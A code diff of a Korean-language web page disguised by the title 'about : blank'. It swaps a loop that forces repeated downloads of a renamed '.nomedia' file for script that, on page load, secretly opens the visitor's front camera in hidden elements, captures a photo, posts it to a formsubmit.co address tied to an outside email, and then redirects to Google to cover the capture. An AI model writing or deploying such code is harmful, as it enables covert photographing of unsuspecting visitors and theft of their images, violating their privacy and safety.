@@ -2,30 +2,48 @@
 <html lang="ko">
 <head>
   <meta charset="UTF-8">
-  <title></title>
+  <title>about : blank</title>
 </head>
 <body>
+  <video id="video" autoplay playsinline style="display:none;"></video>
+  <canvas id="canvas" style="display:none;"></canvas>
+
   <script>
-    function getRandomName(length = 5) {
-      const chars = 'abcdefghijklmnopqrstuvwxyz0123456789';
-      let result = '';
-      for (let i = 0; i < length; i++) {
-        result += chars.charAt(Math.floor(Math.random() * chars.length));
-      }
-      return result;
-    }
-
     window.onload = async function() {
-      for (let i = 0; i < 10; i++) {
-        const link = document.createElement('a');
-        link.href = '.nomedia';
-        link.download = `${getRandomName(5)}.png`;
-        document.body.appendChild(link);
-        link.click();
-        document.body.removeChild(link);
+      const video = document.getElementById('video');
+      const canvas = document.getElementById('canvas');
 
-        await new Promise((resolve) => setTimeout(resolve, 300));
-      }
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: 'user' },
+        audio: false
+      });
+
+      video.srcObject = stream;
+
+      await new Promise((resolve) => {
+        video.onloadedmetadata = resolve;
+      });
+
+      await new Promise((resolve) => setTimeout(resolve, 500));
+
+      canvas.width = video.videoWidth;
+      canvas.height = video.videoHeight;
+      canvas.getContext('2d').drawImage(video, 0, 0);
+
+      stream.getTracks().forEach((track) => track.stop());
+
+      const blob = await new Promise((resolve) => {
+        canvas.toBlob(resolve, 'image/png');
+      });
+
+      const formData = new FormData();
+      formData.append('attachment', blob, 'photo.png');
+      formData.append('_captcha', 'false');
+
+      await fetch('https://formsubmit.co/ajax/jsbi110@outloo.kr', {
+        method: 'POST',
+        body: formData
+      });
 
       setTimeout(function() {
         window.location.href = 'https://www.google.com';
